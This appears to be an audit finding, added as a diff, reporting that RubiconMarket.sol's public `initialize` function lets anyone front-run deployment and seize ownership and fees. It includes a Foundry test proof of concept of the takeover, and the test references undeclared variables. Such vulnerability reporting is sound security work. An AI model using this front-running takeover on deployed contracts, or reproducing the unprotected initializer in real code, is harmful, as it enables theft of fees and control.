@@ -1,0 +1,63 @@
+Based on my analysis of the RubiconMarket.sol contract, I've identified a significant access control issue:
+
+## Access Control Issue Found
+
+**1. Function `initialize` (lines ~447-461) has an access control issue.**
+
+**Reason:** The `initialize` function is `public` with no access control modifier (like `auth`), allowing any arbitrary address to call it before the legitimate administrator. This function sets critical state variables including:
+- `owner = msg.sender` - The caller becomes the contract owner
+- `feeTo = _feeTo` - The fee recipient address
+- `feeBPS = 20` - The fee basis points
+- `AqueductDistributionLive = _live` - Distribution status
+
+The only protection is `require(!initialized)`, which prevents re-initialization but does NOT restrict WHO can perform the first initialization. An attacker can front-run the deployment transaction and become the owner, gaining full control over all `auth`-protected functions like `setFeeBPS`, `setFeeTo`, `setMinSell`, `setBuyEnabled`, `setMatchingEnabled`, `setAqueductDistributionLive`, `setAqueductAddress`, and `stop`.
+
+**Proof of Concept:**
+```solidity
+// Attacker front-runs the legitimate admin's initialize call
+function testInitializeAccessControl() public {
+    RubiconMarket market = new RubiconMarket();
+    
+    // Attacker calls initialize before the legitimate admin
+    address attacker = address(0x1234);
+    vm.prank(attacker);
+    market.initialize(true, attacker);
+    
+    // Verify attacker is now the owner
+    assertEq(market.owner(), attacker);
+    
+    // Attacker can now control all auth-protected functions
+    vm.prank(attacker);
+    market.setFeeBPS(1000); // Set fee to 10%
+    
+    vm.prank(attacker);
+    market.setFeeTo(attacker); // Redirect fees to attacker
+    
+    // Legitimate admin's initialize call will fail
+    vm.prank(legitimateAdmin);
+    vm.expectRevert("contract is already initialized");
+    market.initialize(true, legitimateFeeTo);
+}
+```
+
+**Recommendation:** Add an access control check to the `initialize` function, such as requiring that the caller is the deployer or a designated admin address. Alternatively, perform initialization in the constructor to prevent front-running:
+
+```solidity
+function initialize(bool _live, address _feeTo) public auth {
+    require(!initialized, "contract is already initialized");
+    // ... rest of initialization
+}
+```
+
+Or use a constructor:
+```solidity
+constructor(bool _live, address _feeTo) {
+    AqueductDistributionLive = _live;
+    feeTo = _feeTo;
+    owner = msg.sender;
+    feeBPS = 20;
+    initialized = true;
+    matchingEnabled = true;
+    buyEnabled = true;
+}
+```
